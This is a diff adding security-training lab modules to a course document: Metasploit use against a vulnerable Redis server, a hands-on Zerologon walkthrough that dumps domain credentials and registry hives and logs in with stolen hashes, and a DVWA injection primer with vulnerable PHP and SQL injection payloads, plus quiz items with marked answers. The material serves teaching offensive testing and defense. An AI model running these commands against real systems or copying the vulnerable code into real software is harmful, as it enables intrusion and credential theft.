@@ -630,7 +630,306 @@ Kubernetes is the most flexible and widely adopted container orchestration syste
 
 ### Metasploit Basics
 
+The Metasploit Framework is one of the most useful testing tools available to security professionals. Using Metasploit, you can access disclosed exploits for a wide variety of applications and operating systems. You can automatically scan, test, and exploit systems using code that other hackers have written.
+
+In this module, you will learn how to run a simple Metasploit module against a vulnerable Redis server.
+
+You are a system engineer at a paper company called Neat Sheets. Recently, the development department requested a Redis installation on one of the servers, as it is developer friendly and it supports a large variety of programming languages. They say that it is also really fast and that fact piqued your interest as well.
+
+Your first choice was to install Redis version 5.0.7, but a colleague informed you that this version might be vulnerable to arbitrary code execution. You trust him but you decide to see if it is actually doable. You heard that there is an application called Metasploit out there that is perfect for exactly these cases.
+
+Since you are running Kali Linux, it is already installed and ready to be used.
+
+Introduction
+As with any new application, you want to start with testing its capabilities.
+
+First off, launch Metasploit by running this command in your terminal:
+
+msfconsole
+
+Your terminal prompt changed to msf >.
+
+Next, you can run help to see the help menu. This will show you the list of all available commands.
+
+Note: You can use the ctrl + shift + f combination to find a string inside the terminal data.
+
+Correct	
+Which command gets the value of a global variable?
+
+getg
+
+Which command routes traffic through a session?
+route
+
+Which command searches module names and descriptions?
+search
+
+Module Search
+Now that you know what different commands you can use in Metasploit, it is time to choose the right module to test your Redis server.
+
+You can run search to look for modules if you already have an idea of what you want to do. For example, this command will search for exploits and scripts related to MySQL:
+
+search mysql
+
+You can also run help search to display the filters that can be used with search. For example, you can search by the CVE year, platform name, or module type.
+
+search cve:2009 type:exploit
+
+Using a Module
+After selecting the module, you just need to set the variables and you can start exploiting.
+
+You can do this by running use to select the chosen module:
+
+use exploit/linux/redis/redis_replication_cmd_exec
+
+Now you have to configure framework options and parameters for the module using set. For example, to set the target host for exploitation, you can run:
+
+set RHOSTS <host address>
+
+You will need to do this for LHOST, RHOSTS, and SRVHOST variables with set to specify the source and target IPs found below:
+
+set lhost 192.168.6.1
+set rhosts 192.168.6.2
+set srvhost 192.168.6.1
+Finally, execute the exploit command to run the exploit.
+
+exploit
+In Metasploit, LHOST, RHOST, and SRVHOST are some of the most commonly used variable names. LHOST refers to the IP of your machine, which is usually used to create a reverse connection to your machine after the attack succeeds. RHOST (or RHOSTS for some modules) refers to the IP address of the target host. SRVHOST is where the module will connect to download additional payload elements.
+
+
 ### CVE-2020-1472 Zerologon
+
+Zerologon is the human name for a vulnerability in the Microsoft's Netlogon process that is officially identified as CVE-2020-1472. It’s called Zerologon since there is a flaw in the logon process — the initialization vector that should always be a random number is set to zeros. This allows an attacker to target Microsoft AD domain controllers and impersonate any computer.
+
+Here, we will walk you through exploiting Windows Domain Controller with Zerologon to give you some hands-on experience.
+
+LEARNING OUTCOMES
+
+Understand how Zerologon POC works.
+
+In September 2020, Secura published details of a critical severity security vulnerability in Windows Server. This vulnerability allows an attacker with network access to a Domain Controller (DC) to obtain Domain Administrator access on that machine.
+
+Vulnerability Overview
+Building on previous work (CVE-2019-1424 - CVSS 8.1), Tom Tervoort at Secura discovered an extremely severe vulnerability in a core service of Windows Server. This vulnerability allows an attacker to reliably obtain Domain Administrator credentials from any Domain Controller they can send network traffic to. Because of the criticality of the service attacked (Netlogon) and of the server it resides on (Domain Controller), this vulnerability is extremely difficult to mitigate through any other means than applying the now-available patch.
+
+Soon after the release of Secura's detailed whitepaper (concurrent with Microsoft's release of patches), proof of concept code was broadly distributed which allows this vulnerability to be reliably exploited.
+
+CVSS Base Score: 10.0
+CVSS Vector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+Attack Vector: Network
+Attack Complexity: Low
+Privileges Required: None
+User Interaction: None
+Scope: Changed
+Confidentiality Impact: High
+Integrity Impact: High
+Availability Impact: High
+
+Lab info:
+Domain Controller NetBIOS name: DC
+Domain Name: Contoso.Azure
+Domain Controller IP: 192.168.0.4
+Domain Controller Administrator user: ContosoAdmin
+
+https://www.secura.com/blog/zero-logon
+https://github.com/dirkjanm/CVE-2020-1472
+
+Zerologon Exploit
+Background information
+Affected Services
+This vulnerability impacts the Netlogon service on a Domain Controller. It allows an attacker to gain access to a Domain Administrator account.
+
+Domain Controller
+A Domain Controller is a Windows server responsible for maintaining information about shared resources on a Windows-based network. It is responsible for maintaining network user accounts. These accounts allow users to log in on other machines on the same network.
+
+Domain Administrator
+A Domain Administrator is a user account that has privileges to modify information concerning other user accounts as well as network information on a Domain Controller. A Domain Administrator is usually also a Local Administrator on all computers connected to the domain. In most instances, a Domain Administrator has full access to all machines joined to the domain.
+
+Netlogon
+Netlogon is a service that runs on the Domain Controller. This service is responsible for authenticating user logins — effectively verifying the user is who they claim to be. As this function is one of the core functions of a Domain Controller, the Netlogon service cannot be stopped or firewalled off from networks of domain-joined computers.
+
+Vulnerability and Exploitation
+The Netlogon RPC service, used for computer and user authentication in Windows, also allows a computer to update its computer password within the domain. For a number of historical reasons, this service does not use standard authentication protocols to authenticate the computer. The vulnerability exists within the non-standard method used to authenticate.
+
+You can read more about it in the CVE-2020-1472 Zerologon Vulnerability Walkthrough theory module that goes in-depth on this exploit.
+
+Let's begin
+You are logged into a Kali Linux machine with Undercover Mode enabled.
+
+To begin, you need to activate the impacket virtual environment.
+Change the directory to ~/impacket and activate the impacket virtual environment: source impacket/bin/activate.
+
+Now you are ready to run the exploit.
+Change Directory to examples/CVE-2020-1472 where you'll find cve-2020-1472-exploit.py To run the exploit execute it as shown here:
+
+./cve-2020-1472-exploit.py -n <NetBIOS computer name> -t <IP address>
+You will get a success note and a question asking you whether you want to continue and exploit the Zerologon vulnerability. As a curious person, you choose 'y' (yes) to continue and exploit.
+
+
+Further Exploit the Server
+After you have successfully set the DC account password to an empty string, you can continue to dump the credentials.
+To do that, you need to use secretsdump.py. Example: secretsdump.py -no-pass -just-dc <Domain/NETBIOS_NAME\$@IP>
+
+Now that you have the hashes, find the hash for ContosoAdmin:500 account and log in to the server:
+Example: wmiexec.py -hashes <hash> <Domain/UserAccount@IP>
+
+And just to verify that you have access to Active Directory you disable the Lana Banana user account.
+While in DC command prompt execute: net user Lana /active:no
+
+
+Restore Password
+You need to restore the DC password in order for it to continue functioning properly.
+Copy and paste the following code block into the Command Prompt window. This will first save SAM hives to the Domain Controller, then copy the hives to KALI and then delete them from Domain Controller.
+
+reg save HKLM\SYSTEM system.save
+reg save HKLM\SAM sam.save
+reg save HKLM\SECURITY security.save
+get system.save
+get sam.save
+get security.save
+del /f system.save
+del /f sam.save
+del /f security.save
+You now have the files needed to restore the password in your Kali.
+Exit command prompt by typing Exit and hitting enter. This will throw you back into Kali shell.
+
+While back in the shell, execute the following to parse the sam files:
+secretsdump.py -sam sam.save -system system.save -security security.save LOCAL
+
+As a final step, find the "$MACHINE.ACC:plain_password_hex" account hash and run:
+reinstall_original_pw.py <DC_NETBIOS_NAME> <DC_IP_ADDR> <ORIG_NT_HASH>
+
+Note: It may take more than one run of reinstall_original_pw.py to restore the password.
+
+### Introduction to Injection Attacks
+
+Injection attacks are class of web attacks where something unexpected is passed as an input to a web processor. This module explores the concept and some of the mitigation techniques at a high level.
+
+LEARNING OUTCOMES
+
+Know about Command Injection
+Understands Command Injection
+Knows about Command Injection
+Understands SQL Injection
+
+You have probably heard about various kinds of "injection attacks" at some point. This module will give a hands-on introduction to two common types, command injection and SQL injection.
+
+Dynamic Web Content
+Before looking at how web functions can be abused, take a moment to make sure you are familiar with how they are typically used
+
+How does it work?
+Nearly all web pages are dynamic with some kind of web framework executing on the server based on numerous variables like user profile, output from other systems and input from the user. Similar to other programming languages, these functions can take input and then produce output which can be included in the HTML sent to the client's browser.
+
+It is important to note that the dynamic web code, like ASP.NET or PHP, executes fully in the context of the web server and only the resulting HTML is seen by the client. The DVWA for this module allows you to see what code is running on the server for training purposes.
+
+The code for these languages follows many of the normal constructs for programming where functions can be called with one or more argument variables that adjust exactly what they do.
+
+function(argument)
+Oftentimes (especially with web content), the argument will be a string encapsulated with ' or ". Here is an example of "string argument" being passed to a function.
+
+function("string argument")
+
+DVWA - https://dvwa.co.uk/
+
+User input functions
+Web applications often take input from users to provide some useful function. The DVWA provides a basic interface for you to ping a system from the server. This is a simple method to see if a remote system is online and the latency of your communications to it.
+
+Command Execution Source
+Looking at the source code for the command injection page shows what is going on when you click the Submit button. Here are the three most important lines:
+
+$target = $_REQUEST[ 'ip' ];
+$cmd = shell_exec( 'ping -c 4 ' . $target );
+echo '<pre>'.$cmd.'</pre>';
+The value of the ip field is formatted and passed to a function called shell_exec and the output from that command is returned as part of the HTML encapsulated in <pre> tags.
+
+SQL Input
+Similar to dynamic command execution, websites often want to run queries against databases that are determined at page load time and thus must be executed based on variables.
+
+The source code shows what is happening after you hit submit. Here are the key lines:
+```php
+    // Get input
+    $id = $_REQUEST[ 'id' ];
+    // Check database
+    $query  = "SELECT first_name, last_name FROM users WHERE user_id = '$id';";
+    $result = mysqli_query($GLOBALS["___mysqli_ston"],  $query ) 
+       or die( '<pre>' . ((is_object($GLOBALS["___mysqli_ston"])) ? mysqli_error($GLOBALS["___mysqli_ston"]) : (($___mysqli_res = mysqli_connect_error()) ? $___mysqli_res : false)) . '</pre>' );
+```
+
+Similar to command injection, the user input from the id field is being passed to an internal function, this time mysqli_query. After this, the results are being parsed and formatted to display as part of the web page.
+
+Shell Command Injection
+Now that you understand what is happening with common dynamic web functions, what happens if you send them something unexpected?
+
+Multiple Shell Commands
+Previously, ping -c 4 192.168.6.2 was sent to the shell_exec function by entering "192.168.6.2" in the input box. You can't trivially change the command being run because whatever you type is always prepended with ping -c 4 , so entering something like "turtles" as the IP address will simply result in the ping command failing with an invalid IP address.
+
+However, shell_exec runs the command in the default shell interpreter of the OS (/bin/sh on Linux and cmd.exe on Windows) which means that you can use features of these shells to execute other commands. In this module, the target system is running on Linux, and thus the shell supports using ; to combine multiple commands.
+
+Common Injection Objectives
+With this information, you now can execute arbitrary commands in the context of the web application. If the system is properly set up, this process will have very limited privileges preventing you from trivially taking over the whole system, but you can now find out more information about the system itself, potentially leading to privilege escalation attacks or more likely use the system as a relay to connect to other systems behind a firewall.
+
+Defenses
+The main form of defense against injection attacks is validation of input. With the previous example you might think we can simply block ; characters which would indeed block the specific method used, but that isn't the only method to achieve command injection.
+
+A better approach is to make sure that the input the user types is itself validly formatted according to what you expect. This is an example of such a validation function that looks at the user's input and verifies it is a valid IPv4 address.
+```php
+$target = $_REQUEST["ip"];
+$octet = explode(".", $target); // Split the IP into 4 octects
+// Only execute IF each octet is an integer and there are exactly 4 of them
+if ((is_numeric($octet[0])) && (is_numeric($octet[1])) && (is_numeric($octet[2])) && (is_numeric($octet[3])) && (sizeof($octet) == 4)  ) {
+  // If the check passed, reassemble the IP address and execute
+  $target = $octet[0].'.'.$octet[1].'.'.$octet[2].'.'.$octet[3];
+  $cmd = shell_exec( 'ping  -c 3 ' . $target );
+}
+```
+Can you determine a way to bypass the above function?
+
+
+SQL Injection
+Next, compare and contrast SQL injection with what you now know about command injection.
+
+Altering the Input
+Previously you saw that you have control over the $id variable in this string which ends up being passed to the database:
+
+SELECT first_name, last_name FROM users WHERE user_id = '$id'
+Again, anything we enter will be prepended by everything up to the first ' but this still gives opportunities to modify the SQL string to do things that likely violate security boundaries, in particular the WHERE filter for this example.
+
+The following SQL query string adds some boolean logic to effectively remove the WHERE filter since '1' = '1' will always be true.
+
+SELECT first_name, last_name FROM users WHERE user_id = '2' OR '1' = '1'
+
+Common SQL Injection Objectives
+Common objectives of SQL injection are
+
+Extracting entire database contents
+Authentication bypass
+Altering database contents
+Arbitrary code execution is possible in some cases, but it requires the static portion of the query to have very specific contents. In most cases, achieving authentication bypass or dumping credentials from all users (including application admins) is enough of a goal by itself and enables further compromises.
+
+In the previous example, you manipulated the WHERE statement to print all rows from the database, but it still only selected the first and last names for each user because of the first part of the query. Using the UNION operator in SQL, you can append multiple searches together similar to using the ; for command injection and then retrieve any data from the database.
+
+SELECT first_name, last_name FROM users WHERE user_id = '%' AND 1=0 UNION SELECT null, concat(first_name,0x2c,last_name,0x2c,user,0x2c,password) FROM users #';
+Note that UNION requires both queries to return the same number of columns so concatenation is usually needed to match the first part of the query. There also would need to be some exploration of the database to determine the exact names of the various fields.
+
+Possible Defenses
+Similar to command injection attacks, web programming languages have a variety of functions available to validate user input and make sure nothing nefarious is happening. However, the best defense is to use a prepared statement where the options are chosen by but not derived from the user input. This ensures that only certain types of data can be passed in and interpreted by the query processor and eliminates the possibility of injection.
+
+If you must take user elements, here is an example where the mysql_real_escape_string function will remove characters like ' from the user input to make sure extra query elements aren't being passed in. Defenses like this are not perfect!
+```php
+$id = $_GET['id'];
+$id = stripslashes($id);
+$id = mysql_real_escape_string($id);
+    if (is_numeric($id)){
+        $getid = "SELECT first_name, last_name FROM users WHERE user_id = '$id'";
+    ...
+```
+Depending on your web programming language, similar functions will be available.
+
+Which of the following best describes the common vulnerability of injection seen in this module?
+
+ Data from a user interpreted as code. [x]
+ User able to execute commands.
+ Bad coding practices.
 
 ### Vim Usage: Beginner
 
